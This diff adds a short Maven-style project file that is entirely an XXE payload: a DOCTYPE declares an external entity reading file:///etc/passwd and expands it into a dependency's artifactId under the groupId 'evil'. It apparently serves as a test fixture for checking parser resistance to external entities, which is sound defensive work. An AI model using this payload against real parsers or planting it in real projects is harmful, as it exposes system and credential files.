@@ -1,0 +1,11 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE project [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<project>
+    <dependencies>
+        <dependency>
+            <groupId>evil</groupId>
+            <artifactId>&xxe;</artifactId>
+            <version>1.0</version>
+        </dependency>
+    </dependencies>
+</project>
